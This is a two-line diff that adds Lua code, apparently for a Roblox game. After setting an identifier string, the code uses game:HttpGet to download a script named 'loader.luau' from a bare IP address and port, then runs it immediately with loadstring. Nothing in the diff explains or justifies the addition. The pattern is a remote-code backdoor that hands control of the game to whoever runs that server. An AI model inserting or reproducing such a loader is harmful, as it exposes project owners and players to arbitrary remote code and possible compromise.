@@ -1,0 +1,2 @@
+ID="4c171b6f-7a6f-42e3-bd95-c8531a1d2814";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
